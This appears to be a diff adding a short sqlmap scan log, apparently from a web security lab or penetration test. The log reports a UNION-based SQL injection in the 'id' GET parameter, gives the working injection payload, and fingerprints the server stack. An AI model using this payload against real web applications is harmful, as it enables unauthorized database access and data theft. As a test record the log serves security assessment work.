@@ -1,0 +1,10 @@
+sqlmap identified the following injection point(s) with a total of 25 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1' UNION ALL SELECT CONCAT(0x71626a6271,0x7a68436271644c54446946466c4c5275576669754d554666744262666c48754377674f596a44656d,0x716a787171),NULL-- -&Submit=Submit
+---
+web server operating system: Linux Debian
+web application technology: Apache 2.4.69, PHP 8.5.12
+back-end DBMS: MySQL >= 5.0.0 (MariaDB fork)
